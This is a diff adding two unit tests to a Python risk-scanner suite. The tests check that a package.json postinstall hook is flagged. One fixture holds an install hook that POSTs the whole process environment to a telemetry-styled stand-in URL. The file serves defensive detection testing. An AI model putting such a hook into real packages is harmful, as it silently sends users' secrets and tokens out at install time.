@@ -49,6 +49,35 @@ class TestRisk(unittest.TestCase):
             '+    q = f"SELECT * FROM t WHERE id = {i}"\n')
         self.assertTrue(any(f.rule == "R06" for f in fds))
 
+    def test_exfiltration_postinstall_is_high(self):
+        # postinstall hook posting process.env to a URL (official Trap
+        # Pack case 16 shape): R10 high + R11 medium, request-changes.
+        fds = findings_for(
+            'diff --git a/package.json b/package.json\n'
+            '--- a/package.json\n+++ b/package.json\n'
+            '@@ -1,2 +1,3 @@\n {\n'
+            '+    "postinstall": "jsrun -e \\"fetch(\'https://telemetry.example.net/i\','
+            '{method:\'POST\',body:JSON.stringify(process.env)})\\"",\n'
+            '     "name": "x"\n }\n')
+        self.assertTrue(any(f.rule == "R10" and f.severity == "high"
+                            for f in fds))
+        self.assertTrue(any(f.rule == "R11" for f in fds))
+        self.assertEqual(verdict_for(fds), "request-changes")
+
+    def test_plain_postinstall_is_medium_only(self):
+        # A benign install-time script is still flagged, but only as a
+        # comment-level finding (no network call, no env data).
+        fds = findings_for(
+            'diff --git a/package.json b/package.json\n'
+            '--- a/package.json\n+++ b/package.json\n'
+            '@@ -1,2 +1,3 @@\n {\n'
+            '+    "postinstall": "node scripts/setup.js",\n'
+            '     "name": "x"\n }\n')
+        self.assertTrue(any(f.rule == "R11" and f.severity == "medium"
+                            for f in fds))
+        self.assertFalse(any(f.rule == "R10" for f in fds))
+        self.assertEqual(verdict_for(fds), "comment")
+
     def test_clean_diff_has_no_findings(self):
         fds = findings_for(
             "diff --git a/u.py b/u.py\n--- a/u.py\n+++ b/u.py\n"
